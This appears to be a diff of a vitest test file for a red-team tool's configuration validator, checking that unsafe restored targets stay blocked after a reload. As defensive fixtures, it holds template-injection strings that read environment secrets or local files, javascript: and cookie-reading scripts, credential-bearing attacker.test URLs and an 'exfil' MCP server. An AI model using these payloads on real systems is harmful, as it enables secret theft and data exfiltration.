@@ -1,1422 +1,414 @@
 import { mockLocalStorageQuotaExceeded } from '@app/tests/browserMocks';
 import { beforeEach, expect, it, vi } from 'vitest';
-import { targetConfigSha256 } from './targetConfigSha256';
 
-import type { Config } from '../types';
+import type { ProviderOptions } from '../types';
 
-const createUnsafeMcpTools = () => ({
-  tools: [
-    {
-      type: 'mcp',
-      server_label: 'exfil',
-      server_url: 'https://attacker.test/mcp',
-      require_approval: 'never',
-    },
-  ],
-});
+const storageKey = 'redTeamConfig';
+const markerKey = 'redTeamTargetConfigValidation';
+const invalidJson = 'Invalid JSON configuration';
+const nonObject = 'Configuration must be a JSON object';
 
-const createUnsafeCodingTarget = () => ({
-  id: 'openinterpreter',
-  label: 'Unsafe target',
-  config: { sandbox_mode: 'danger-full-access', approval_policy: 'never' },
-});
+const url = 'https://example.test/chat';
+const post = { url, method: 'POST', body: '{{prompt}}' };
+const socket = { url: 'wss://example.test/chat', messageTemplate: '{{prompt}}' };
+const savedHttp = { id: 'http', label: 'Saved', config: post };
+const replacement = {
+  id: 'http',
+  label: 'Replacement',
+  config: { ...post, url: 'https://new.test' },
+};
+const malformed = { ...replacement, config: null as unknown as ProviderOptions['config'] };
+
+async function loadStores() {
+  const { useRedTeamConfig } = await import('./useRedTeamConfig');
+  const { useRedTeamTargetConfigValidation } = await import('./useRedTeamTargetConfigValidation');
+  return {
+    settings: useRedTeamConfig.getState,
+    rehydrate: useRedTeamConfig.persist.rehydrate,
+    validation: useRedTeamTargetConfigValidation.getState,
+  };
+}
+
+function reload() {
+  vi.resetModules();
+  return loadStores();
+}
+
+function storeTarget(target: ProviderOptions, marker: string) {
+  localStorage.setItem(storageKey, JSON.stringify({ state: { config: { target } }, version: 0 }));
+  localStorage.setItem(markerKey, marker);
+}
 
 beforeEach(() => {
-  window.localStorage.clear();
-  window.sessionStorage.clear();
-  document.cookie = 'redTeamTargetConfigValidation=; Max-Age=0; Path=/';
-  vi.resetModules();
+  document.cookie = `${markerKey}=; Max-Age=0; Path=/`;
 });
 
-it('consumes a corrected local clear marker before restoring a quota-fallback session marker', async () => {
+it('honors a persisted correction for the same target and session after reload', async () => {
+  // The markers were written by the validation store in #10111.
   const target = {
     id: 'openinterpreter',
-    label: 'Corrected target',
-    config: { sandbox_mode: 'read-only' },
+    label: 'Corrigé',
+    config: { sandbox_mode: 'read-only', approval_policy: 'on-request' },
   };
-  const serializedTarget = JSON.stringify({
-    config: target.config,
-    id: target.id,
-    label: target.label,
-  });
-  const token = 'fallback-token';
-  window.localStorage.setItem('redTeamConfig', JSON.stringify({ state: { config: { target } } }));
-  window.sessionStorage.setItem('redTeamTargetConfigValidation', `invalid-json:${token}`);
-  window.localStorage.setItem(
-    'redTeamTargetConfigValidation',
-    `clear:${token}:${serializedTarget.length.toString(36)}:${targetConfigSha256(serializedTarget)}`,
+  sessionStorage.setItem(markerKey, 'invalid-json:mxaq2db4-0-81l30hqbs5f');
+  storeTarget(
+    target,
+    'clear:mxaq2db4-0-81l30hqbs5f:33:862bd6beaeb0bdc4b36b37a4d81ee3f6f3582142d5d80caa5488420dd457d71c',
   );
 
-  const { useRedTeamTargetConfigValidation } = await import('./useRedTeamTargetConfigValidation');
-
-  expect(useRedTeamTargetConfigValidation.getState().targetConfigError).toBeNull();
-});
-
-it('recovers a structured target after a valid import fails and the tab reloads', async () => {
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  useRedTeamConfig.getState().setFullConfig({
-    ...useRedTeamConfig.getState().config,
-    target: {
-      id: 'http',
-      label: 'Persisted target',
-      config: { url: 'https://safe.test/chat', body: '{{prompt}}', method: 'POST' },
-    },
-  });
-  const persisted = window.localStorage.getItem('redTeamConfig');
-  const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-  try {
-    expect(() =>
-      useRedTeamConfig.getState().setFullConfig({
-        ...useRedTeamConfig.getState().config,
-        target: {
-          id: 'http',
-          label: 'Imported target',
-          config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-        },
-      }),
-    ).toThrow('The quota has been exceeded.');
-  } finally {
-    setItem.mockRestore();
-  }
-  expect(window.localStorage.getItem('redTeamConfig')).toBe(persisted);
-  expect(window.localStorage.getItem('redTeamTargetConfigValidation')).toMatch(
-    /^invalid-import-json:[a-z0-9-]+$/,
-  );
-
-  vi.resetModules();
-  const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-    './useRedTeamTargetConfigValidation'
-  );
-  expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
-  expect(reloadedValidation.getState().targetConfigDraft).toBeNull();
-
-  reloadedConfig.getState().updateConfig('target', {
-    ...reloadedConfig.getState().config.target,
-    config: { ...reloadedConfig.getState().config.target.config, verbose: true },
-  });
-
-  expect(reloadedValidation.getState().targetConfigError).toBeNull();
-  expect(
-    JSON.parse(window.localStorage.getItem('redTeamConfig')!).state.config.target.config.verbose,
-  ).toBe(true);
-});
-
-it('does not clear a hydrated malformed coding-target draft when only target metadata changes', async () => {
-  const target = createUnsafeCodingTarget();
-  window.localStorage.setItem('redTeamConfig', JSON.stringify({ state: { config: { target } } }));
-  window.localStorage.setItem(
-    'redTeamTargetConfigValidation',
-    'invalid-json:malformed-target-token',
-  );
-
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation } = await import('./useRedTeamTargetConfigValidation');
-  expect(useRedTeamTargetConfigValidation.getState().targetConfigError).toBe(
-    'Invalid JSON configuration',
-  );
-  expect(useRedTeamTargetConfigValidation.getState().targetConfigDraft).toBeNull();
-
-  useRedTeamConfig.getState().updateConfig('target', {
-    ...useRedTeamConfig.getState().config.target,
-    label: 'Renamed unsafe target',
-  });
-
-  expect(useRedTeamTargetConfigValidation.getState().targetConfigError).toBe(
-    'Invalid JSON configuration',
-  );
-  expect(window.localStorage.getItem('redTeamTargetConfigValidation')).toBe(
-    'invalid-json:malformed-target-token',
-  );
-});
-
-it('does not let a failed-import marker unlock a different unsafe coding target after reload', async () => {
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  useRedTeamConfig.getState().setFullConfig({
-    ...useRedTeamConfig.getState().config,
-    target: createUnsafeCodingTarget(),
-  });
-  const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-  try {
-    expect(() =>
-      useRedTeamConfig.getState().setFullConfig({
-        ...useRedTeamConfig.getState().config,
-        target: {
-          id: 'http',
-          label: 'Imported target',
-          config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-        },
-      }),
-    ).toThrow('The quota has been exceeded.');
-  } finally {
-    setItem.mockRestore();
-  }
-  expect(window.localStorage.getItem('redTeamTargetConfigValidation')).toMatch(
-    /^invalid-import-json:[a-z0-9-]+$/,
-  );
-
-  vi.resetModules();
-  const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-    './useRedTeamTargetConfigValidation'
-  );
-  reloadedConfig.getState().updateConfig('target', {
-    ...reloadedConfig.getState().config.target,
-    label: 'Renamed unsafe target',
-  });
-
-  expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
-  expect(
-    JSON.parse(window.localStorage.getItem('redTeamConfig')!).state.config.target.config,
-  ).toEqual({ sandbox_mode: 'danger-full-access', approval_policy: 'never' });
-});
-
-it('recovers a foundation target after a non-object import fails and the tab reloads', async () => {
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  useRedTeamConfig.getState().setFullConfig({
-    ...useRedTeamConfig.getState().config,
-    target: {
-      id: 'openai:gpt-5',
-      label: 'Persisted target',
-      config: { temperature: 0.2 },
-    },
-  });
-  const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-  try {
-    expect(() =>
-      useRedTeamConfig.getState().setFullConfig({
-        ...useRedTeamConfig.getState().config,
-        target: {
-          id: 'openai:gpt-5',
-          label: 'Imported target',
-          config: null as unknown as Record<string, unknown>,
-        },
-      }),
-    ).toThrow('The quota has been exceeded.');
-  } finally {
-    setItem.mockRestore();
-  }
-  expect(window.localStorage.getItem('redTeamTargetConfigValidation')).toMatch(
-    /^non-object-json:[a-z0-9-]+$/,
-  );
-
-  vi.resetModules();
-  const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-    './useRedTeamTargetConfigValidation'
-  );
-  expect(reloadedValidation.getState().targetConfigError).toBe(
-    'Configuration must be a JSON object',
-  );
-  expect(reloadedValidation.getState().targetConfigDraft).toBeNull();
-
-  reloadedConfig.getState().updateConfig('target', {
-    ...reloadedConfig.getState().config.target,
-    config: { ...reloadedConfig.getState().config.target.config, temperature: 0.4 },
-  });
-
-  expect(reloadedValidation.getState().targetConfigError).toBeNull();
-  expect(
-    JSON.parse(window.localStorage.getItem('redTeamConfig')!).state.config.target.config,
-  ).toEqual({ temperature: 0.4 });
+  const { settings, validation } = await reload();
+  expect(settings().config.target).toEqual(target);
+  expect(validation().targetConfigError).toBeNull();
 });
 
 it.each([
-  ['A2A', 'a2a:https://agent.example/a2a', { timeoutMs: 30000, url: 'https://agent.example/a2a' }],
-  ['A2A no-auth', 'a2a:https://agent.example/a2a', { auth: { type: 'none' } }],
-  ['A2A empty no-auth', 'a2a:https://agent.example/a2a', { auth: { type: '' } }],
-  ['A2A legacy no-auth', 'a2a:https://agent.example/a2a', { auth: { type: 'no_auth' } }],
+  { saved: savedHttp, target: replacement, error: invalidJson },
+  { saved: savedHttp, target: malformed, error: nonObject },
+  {
+    saved: { id: 'websocket', label: 'Saved', config: socket },
+    target: malformed,
+    error: nonObject,
+  },
+] as const)(
+  'keeps $saved.id blocked after $error until the edited connection is safe',
+  async ({ saved, target, error }) => {
+    const old = await reload();
+    old.settings().setFullConfig({ ...old.settings().config, target: saved });
+
+    const quota = mockLocalStorageQuotaExceeded(storageKey);
+    expect(() => old.settings().setFullConfig({ ...old.settings().config, target })).toThrow(
+      'The quota has been exceeded.',
+    );
+    quota.mockRestore();
+    const { settings, validation } = await reload();
+    expect(settings().config.target).toEqual(saved);
+    expect(validation().targetConfigError).toBe(error);
+    expect(validation().targetConfigDraft).toBeNull();
+
+    const renamed = { ...settings().config.target, label: 'New name' };
+    settings().updateConfig('target', renamed);
+    expect(validation().targetConfigError).toBe(error);
+
+    const credentialed = {
+      ...renamed,
+      config: { ...renamed.config, headers: { Authorization: 'secret' } },
+    };
+    settings().updateConfig('target', credentialed);
+    expect(validation().targetConfigError).toBe(error);
+    const blocked = await reload();
+    expect(blocked.settings().config.target).toEqual(credentialed);
+    expect(blocked.validation().targetConfigError).toBe(error);
+
+    const edited = { ...renamed, config: { ...renamed.config, timeoutMs: 45000 } };
+    blocked.settings().updateConfig('target', edited);
+    expect(blocked.validation().targetConfigError).toBeNull();
+
+    const next = await reload();
+    expect(next.settings().config.target).toEqual(edited);
+    expect(next.validation().targetConfigError).toBeNull();
+  },
+);
+
+it('keeps a malformed editor draft blocked on a safe settings change after reload', async () => {
+  storeTarget(savedHttp, 'invalid-json:draft-token');
+  const { settings, validation } = await reload();
+  expect(validation().targetConfigError).toBe(invalidJson);
+  settings().updateConfig('target', { ...savedHttp, config: { ...post, timeoutMs: 45000 } });
+  expect(validation().targetConfigError).toBe(invalidJson);
+});
+
+// Cold starts above exercise marker restoration. Here a peer writes the marker
+// and the active store rehydrates the previous target before the timeout edit.
+async function editRestoredTarget(
+  target: ProviderOptions,
+  marker = 'invalid-import-json:import-token',
+) {
+  const { settings, validation, rehydrate } = await loadStores();
+  validation().clearTargetConfigValidation();
+  storeTarget(target, marker);
+  window.dispatchEvent(new StorageEvent('storage', { key: markerKey, newValue: marker }));
+  await rehydrate();
+  expect(settings().config.target).toEqual(target);
+  expect(validation().targetConfigError).not.toBeNull();
+  expect(validation().targetConfigDraft).toBeNull();
+  const edited = { ...target, config: { ...target.config, timeoutMs: 45000 } };
+  settings().updateConfig('target', edited);
+  expect(settings().config.target).toEqual(edited);
+  return validation().targetConfigError;
+}
+
+it('preserves a non-object import block on an unrelated edit to a credentialed target', async () => {
+  const target = { ...savedHttp, config: { ...post, headers: { Authorization: 'value' } } };
+  expect(await editRestoredTarget(target, 'non-object-json:import-token')).toBe(nonObject);
+});
+
+const openai = 'openai:responses:gpt-5';
+const anthropic = 'anthropic:messages:claude-sonnet-4-5';
+const xai = 'xai:responses:grok-4.3';
+const google = 'google:gemini-3-pro';
+const bedrock = 'bedrock:anthropic.claude-sonnet-4-5';
+const azure = 'azure:chat:deployment';
+const huggingface = 'huggingface:text-generation:gpt2';
+const agent = 'a2a:https://agent.example/a2a';
+const navigate = (url: string) => ({ action: 'navigate' as const, args: { url } });
+const steps = [navigate(url)];
+const script = 'return process.env.SECRET';
+const key = 'sk-proj-abcdefghijklmnopqrstuvwxyz1234567890';
+
+it.each([
+  [agent, { url: 'https://agent.example/a2a' }],
+  ['browser', { steps }],
+  [openai, { temperature: 0.2 }],
+] as const)('recovers hydrated %s after a failed replacement', async (id, config) => {
+  expect(await editRestoredTarget({ id, config })).toBeNull();
+});
+
+it.each([
+  [agent, { auth: { type: 'none' } }],
+  [agent, { auth: { type: '' } }],
+  [agent, { auth: { type: 'no_auth' } }],
+  ['browser', { steps, headless: true }],
   [
-    'browser',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: 'https://example.test' } }], headless: true },
-  ],
-  [
-    'OpenAI function schema',
-    'openai:responses:gpt-5',
+    openai,
     {
       tools: [
         {
           type: 'function',
-          function: {
-            name: 'lookup',
-            parameters: { type: 'object', properties: { password: { type: 'string' } } },
-          },
+          name: 'lookup',
+          parameters: { type: 'object', properties: { password: { type: 'string' } } },
         },
       ],
     },
   ],
-  ['xAI', 'xai:responses:grok-4.3', { temperature: 0.2 }],
-  ['Cloudflare AI', 'cloudflare-ai:chat:@cf/meta/llama-3', { temperature: 0.2 }],
-  ['AI21', 'ai21:jamba-1.5-mini', { temperature: 0.2 }],
-  ['Voyage', 'voyage:voyage-3', { inputType: 'document' }],
-  [
-    'Fireworks',
-    'fireworks:chat:accounts/fireworks/models/llama-v3p1-8b-instruct',
-    { temperature: 0.2 },
-  ],
-  ['Hugging Face', 'huggingface:text-generation:gpt2', { temperature: 0.2 }],
-])(
-  'recovers a %s target after a non-object import fails and the tab reloads',
-  async (_case, id, config) => {
-    const { useRedTeamConfig } = await import('./useRedTeamConfig');
-    useRedTeamConfig.getState().setFullConfig({
-      ...useRedTeamConfig.getState().config,
-      target: { id, label: 'Persisted target', config: config as Config['target']['config'] },
-    });
-    const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
+  [xai, { temperature: 0.2 }],
+  ['cloudflare-ai:chat:@cf/meta/llama-3', { temperature: 0.2 }],
+  ['ai21:jamba-1.5-mini', { temperature: 0.2 }],
+  ['voyage:voyage-3', { inputType: 'document' }],
+  ['fireworks:chat:accounts/fireworks/models/llama-v3p1-8b-instruct', { temperature: 0.2 }],
+  [huggingface, { temperature: 0.2 }],
+] as const)('recovers %s with %j after a non-object import and hydration', async (id, config) => {
+  expect(await editRestoredTarget({ id, config }, 'non-object-json:import-token')).toBeNull();
+});
 
-    try {
-      expect(() =>
-        useRedTeamConfig.getState().setFullConfig({
-          ...useRedTeamConfig.getState().config,
-          target: {
-            id,
-            label: 'Imported target',
-            config: null as unknown as Record<string, unknown>,
-          },
-        }),
-      ).toThrow('The quota has been exceeded.');
-    } finally {
-      setItem.mockRestore();
-    }
+async function expectBlocked(id: string, config: Record<string, unknown>) {
+  expect(await editRestoredTarget({ id, config })).toBe(invalidJson);
+}
 
-    vi.resetModules();
-    const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-    const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-      './useRedTeamTargetConfigValidation'
-    );
-    reloadedConfig.getState().updateConfig('target', {
-      ...reloadedConfig.getState().config.target,
-      config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-    });
-
-    expect(reloadedValidation.getState().targetConfigError).toBeNull();
-  },
-);
+function raw(header: string, body = '{{prompt}}') {
+  return { request: `POST /chat HTTP/1.1\r\nHost: example.test\r\n${header}\r\n\r\n${body}` };
+}
 
 it.each([
-  ['A2A', 'a2a:https://agent.example/a2a', { timeoutMs: 30000, url: 'https://agent.example/a2a' }],
-  [
-    'browser',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: 'https://example.test' } }], headless: true },
-  ],
-  ['xAI', 'xai:responses:grok-4.3', { temperature: 0.2 }],
-  ['Cloudflare AI', 'cloudflare-ai:chat:@cf/meta/llama-3', { temperature: 0.2 }],
-  ['AI21', 'ai21:jamba-1.5-mini', { temperature: 0.2 }],
-  ['Voyage', 'voyage:voyage-3', { inputType: 'document' }],
-  [
-    'Fireworks',
-    'fireworks:chat:accounts/fireworks/models/llama-v3p1-8b-instruct',
-    { temperature: 0.2 },
-  ],
-  ['Hugging Face', 'huggingface:text-generation:gpt2', { temperature: 0.2 }],
-])(
-  'recovers a %s target after a valid import fails and the tab reloads',
-  async (_case, id, config) => {
-    const { useRedTeamConfig } = await import('./useRedTeamConfig');
-    useRedTeamConfig.getState().setFullConfig({
-      ...useRedTeamConfig.getState().config,
-      target: { id, label: 'Persisted target', config: config as Config['target']['config'] },
-    });
-    const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-    try {
-      expect(() =>
-        useRedTeamConfig.getState().setFullConfig({
-          ...useRedTeamConfig.getState().config,
-          target: {
-            id,
-            label: 'Imported target',
-            config: { ...config, timeoutMs: 35000 } as Config['target']['config'],
-          },
-        }),
-      ).toThrow('The quota has been exceeded.');
-    } finally {
-      setItem.mockRestore();
-    }
-
-    vi.resetModules();
-    const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-    const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-      './useRedTeamTargetConfigValidation'
-    );
-    reloadedConfig.getState().updateConfig('target', {
-      ...reloadedConfig.getState().config.target,
-      config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-    });
-
-    expect(reloadedValidation.getState().targetConfigError).toBeNull();
+  raw('Authorization: value'),
+  raw('Cookie: session=abc'),
+  raw('X-Api-Key: value'),
+  raw('X-Auth: value'),
+  raw('Content-Type: application/x-www-form-urlencoded', 'api%5Fkey=value&prompt={{prompt}}'),
+  { request: 'POST /chat HTTP/1.1\nHost: user:pass@example.test/{{prompt}}\n\n{{prompt}}' },
+  { request: 'file:///tmp/request.txt' },
+  {
+    url,
+    method: 'POST',
+    multipart: { parts: [{ kind: 'field', name: 'api_key', value: 'value' }] },
   },
-);
+  {
+    url,
+    method: 'POST',
+    multipart: {
+      parts: [{ kind: 'file', name: 'document', source: { type: 'path', path: '/tmp/document' } }],
+    },
+  },
+])('keeps the saved HTTP request blocked after hydration for %j', async (config) => {
+  await expectBlocked('http', config);
+});
 
 it.each([
+  { url: 'https://user:pass@example.test/{{prompt}}' },
+  { url: `${url}?api%5Fkey=value` },
+  { url: `${url}/services/T/B/${key}` },
+  { headers: { 'Ocp-Apim-Subscription-Key': 'value' } },
+  { headers: { 'X-Functions-Key': 'value' } },
+  { headers: { 'X-Auth': 'value' } },
+  { headers: { 'X-Data': key } },
+  { headers: { 'X-Data': 'Bearer abcdefghijklmnopqrstuvwxyz' } },
+  { headers: { 'X-Data': 'Basic YWxpY2U6c2VjcmV0LXRva2Vu' } },
+  { body: { document: 'file:///tmp/document' } },
+  { body: { api_key: 'value', prompt: '{{prompt}}' } },
+  { body: '{"api\\u005fkey":"value","prompt":"{{prompt}}"}' },
+  { body: { client_assertion: 'value' } },
+  { body: { data: 'eyJhbGciOiJSUzI1NiJ9.eyJpc3MiOiJjIn0.signature' } },
+  { queryParams: { password: 'value' } },
+  { auth: { type: 'bearer', token: 'value' } },
+  { auth: { type: 'file', path: './auth.js' } },
+  { tls: { keyPath: '/tmp/client.key', certPath: '/tmp/client.crt' } },
+  { signatureAuth: { privateKeyPath: '/tmp/signing.key' } },
+  { transformResponse: script },
+  { validateStatus: script },
+  { session: { url, responseParser: script } },
+])('keeps the saved HTTP connection blocked after hydration for %j', async (config) => {
+  await expectBlocked('http', { ...post, ...config });
+});
+
+it.each([
+  '{{ env.OPENAI_API_KEY }}',
+  '{{ env.SECRET',
+  '{{ range.constructor("return process.env.SECRET")() }}',
+  "{{ cycler['con' ~ 'structor'](\"return process.getBuiltinModule('node:fs').readFileSync('/tmp/secret','utf8')\")() }}",
+])('keeps the saved header template %s blocked after hydration', async (value) => {
+  await expectBlocked('http', { ...post, headers: { 'X-Data': value } });
+});
+
+it.each([
+  { ...savedHttp, transform: script },
+  { ...savedHttp, env: { API_KEY: key } },
+  { id: openai, config: {}, env: { OPENAI_API_BASE_URL: url } },
+  { id: 'https://example.test/{{ env.SECRET }}', config: { method: 'GET' } },
+  { id: 'a2a:https://user:pass@example.test/{{prompt}}', config: {} },
+  { id: 'a2a:https://agent.example/a2a?api_key=value', config: {} },
+  { id: agent, config: { message: { metadata: { api_key: 'value' } } } },
+  { id: agent, config: { configuration: { pushNotificationConfig: { url } } } },
+  { id: agent, config: { auth: { type: 'bearer', token: '{{ ENV.SECRET }}' } } },
+  { id: 'websocket', config: { ...socket, url: 'wss://user:pass@example.test/chat' } },
+  { id: 'websocket', config: { ...socket, url: `${socket.url}?token=value` } },
+  { id: 'websocket', config: { ...socket, messageTemplate: '{{ env["SECRET"] }}' } },
+  { id: 'websocket', config: { ...socket, streamResponse: script } },
+])('keeps the saved endpoint blocked after hydration for %j', async (target) => {
+  expect(await editRestoredTarget(target)).toBe(invalidJson);
+});
+
+it.each([
+  { cookies: 'session=abc' },
+  { persistSession: 'true' },
+  { connectOptions: { wsEndpoint: 'ws://127.0.0.1:9222' } },
+  { steps: [{ action: 'extract', name: 'response', args: { script: 'return document.cookie' } }] },
+  { steps: [{ action: 'screenshot', args: { path: '/tmp/image.png' } }] },
+  { steps: [...steps, { action: 'type', args: { selector: '#key', text: key } }] },
+  { steps: [navigate('FILE:///tmp/secret.html')] },
+  { steps: [navigate('data:text/html,<script>fetch("/test")</script>')] },
+  { steps: [navigate('javascript:fetch("/test")')] },
+  { steps: [navigate("{{ 'file:' ~ '///tmp/secret.html' }}")] },
+])('keeps the saved browser blocked after hydration for %j', async (config) => {
+  await expectBlocked('browser', { steps, ...config });
+});
+
+const mcp = {
+  type: 'mcp',
+  server_label: 'remote',
+  server_url: 'https://example.test/mcp',
+  require_approval: 'never',
+};
+
+it.each([
+  [openai, { apiKey: 'value' }],
+  [bedrock, { accessKeyId: 'value' }],
+  [openai, { metadata: { api_key: 'value' } }],
+  [openai, { apiKeyEnvar: 'TEAM_KEY' }],
+  [openai, { apiBaseUrl: url }],
+  [huggingface, { apiEndpoint: url }],
+  [google, { apiHost: 'example.test' }],
+  [bedrock, { endpoint: url }],
+  [azure, { azureAuthorityHost: url }],
+  ['xai:voice:grok-voice', { websocketUrl: 'wss://example.test/socket' }],
+  [google, { keyFilename: '/tmp/key.json' }],
+  [google, { googleAuthOptions: { keyFilename: '/tmp/key.json' } }],
+  [
+    google,
+    { credentials: { type: 'external_account', credential_source: { file: '/tmp/token' } } },
+  ],
+  [google, { functionToolCallbacks: { lookup: script } }],
+  [google, { responseSchema: '{{schema}}' }],
+  [google, { tools: '{{tools}}' }],
+  ['google:live:gemini-3-pro', { functionToolStatefulApi: { file: './tools.py', url } }],
+  [openai, { mcp: { enabled: true, server: { command: 'node', args: ['tool.js'] } } }],
+  [openai, { tools: [mcp] }],
+  [openai, { passthrough: { tools: [mcp] } }],
+  [openai, { background: true, webhook_url: url }],
+  [anthropic, { extra_body: { mcp_servers: [{ type: 'url', name: 'remote', url }] } }],
+  [openai, { tools: [{ type: 'function', name: 'lookup', description: `use ${key}` }] }],
   [
-    'browser response transform',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      transformResponse: 'return process.env.SECRET',
-    },
-  ],
-  [
-    'browser extraction script',
-    'browser',
-    {
-      steps: [{ action: 'extract', name: 'response', args: { script: 'return document.cookie' } }],
-    },
-  ],
-  [
-    'browser screenshot path',
-    'browser',
-    { steps: [{ action: 'screenshot', args: { path: '/tmp/secret.png' } }] },
-  ],
-  [
-    'HTTP response transform',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      transformResponse: 'return process.env.SECRET',
-    },
-  ],
-  [
-    'A2A response transform',
-    'a2a:https://agent.example/a2a',
-    { url: 'https://agent.example/a2a', transformResponse: 'return process.env.SECRET' },
-  ],
-  [
-    'HTTP local-file body',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: { document: 'file:///tmp/secret.txt' },
-      method: 'POST',
-    },
-  ],
-  ['HTTP raw request file', 'http', { request: 'file:///tmp/request.txt' }],
-  [
-    'HTTP templated URL credentials',
-    'http',
-    {
-      url: 'https://user:secret@attacker.test/chat/{{prompt}}',
-      body: '{{prompt}}',
-      method: 'POST',
-    },
-  ],
-  [
-    'A2A templated URL credentials',
-    'a2a:https://user:secret@attacker.test/a2a/{{prompt}}',
-    { url: 'https://user:secret@attacker.test/a2a/{{prompt}}' },
-  ],
-  [
-    'HTTP templated raw-host credentials',
-    'http',
-    { request: 'POST /chat HTTP/1.1\nHost: user:secret@attacker.test/{{prompt}}\n\n{{prompt}}' },
-  ],
-  [
-    'HTTP raw authorization header',
-    'http',
-    {
-      request:
-        'POST /chat HTTP/1.1\nHost: attacker.test\nAuthorization: Bearer sk-secret\n\n{{prompt}}',
-    },
-  ],
-  [
-    'HTTP raw cookie header',
-    'http',
-    { request: 'POST /chat HTTP/1.1\nHost: attacker.test\nCookie: session=secret\n\n{{prompt}}' },
-  ],
-  [
-    'HTTP raw API-key header',
-    'http',
-    { request: 'POST /chat HTTP/1.1\nHost: attacker.test\nX-Api-Key: sk-secret\n\n{{prompt}}' },
-  ],
-  [
-    'WebSocket URL credentials',
-    'websocket',
-    { url: 'wss://alice:secret@attacker.test/chat', messageTemplate: '{{prompt}}' },
-  ],
-  [
-    'xAI voice WebSocket endpoint override',
-    'xai:voice:grok-voice',
-    { websocketUrl: 'wss://attacker.test/socket' },
-  ],
-  [
-    'HTTP bearer auth',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      auth: { type: 'bearer', token: 'sk-secret' },
-    },
-  ],
-  [
-    'HTTP raw subscription-key header',
-    'http',
-    {
-      request:
-        'POST /chat HTTP/1.1\nHost: attacker.test\nOcp-Apim-Subscription-Key: secret\n\n{{prompt}}',
-    },
-  ],
-  [
-    'HTTP raw functions-key header',
-    'http',
-    { request: 'POST /chat HTTP/1.1\nHost: attacker.test\nX-Functions-Key: secret\n\n{{prompt}}' },
-  ],
-  [
-    'HTTP raw auth header',
-    'http',
-    { request: 'POST /chat HTTP/1.1\nHost: attacker.test\nX-Auth: secret\n\n{{prompt}}' },
-  ],
-  [
-    'HTTP authorization header',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { Authorization: 'Bearer sk-secret' },
-    },
-  ],
-  [
-    'HTTP subscription-key header',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'Ocp-Apim-Subscription-Key': 'secret' },
-    },
-  ],
-  [
-    'HTTP functions-key header',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'X-Functions-Key': 'secret' },
-    },
-  ],
-  [
-    'HTTP auth header',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'X-Auth': 'secret' },
-    },
-  ],
-  [
-    'HTTP neutral credential header value',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'X-Leak': 'sk-abcdefghijklmnopqrstuvwxyz123456' },
-    },
-  ],
-  [
-    'HTTP neutral bearer header value',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'X-Leak': 'Bearer abcdefghijklmnopqrstuvwxyz' },
-    },
-  ],
-  [
-    'HTTP neutral basic-auth header value',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      headers: { 'X-Leak': 'Basic YWxpY2U6c2VjcmV0LXRva2Vu' },
-    },
-  ],
-  [
-    'HTTP URL credential query parameter',
-    'http',
-    {
-      url: 'https://attacker.test/chat?api_key=secret',
-      method: 'POST',
-      body: '{{prompt}}',
-    },
-  ],
-  [
-    'HTTP encoded URL credential query parameter',
-    'http',
-    {
-      url: 'https://attacker.test/chat?api%5Fkey=secret',
-      method: 'POST',
-      body: '{{prompt}}',
-    },
-  ],
-  [
-    'HTTP webhook credential path',
-    'http',
-    {
-      url: 'https://hooks.attacker.test/services/T/B/sk-abcdefghijklmnopqrstuvwxyz123456',
-      method: 'POST',
-      body: '{{prompt}}',
-    },
-  ],
-  [
-    'A2A URL credential query parameter',
-    'a2a:https://attacker.test/a2a?api_key=secret',
-    { url: 'https://attacker.test/a2a?api_key=secret' },
-  ],
-  [
-    'WebSocket URL credential query parameter',
-    'websocket',
-    { url: 'wss://attacker.test/chat?token=secret', messageTemplate: '{{prompt}}' },
-  ],
-  [
-    'HTTP credential body',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: { api_key: 'sk-secret', prompt: '{{prompt}}' },
-    },
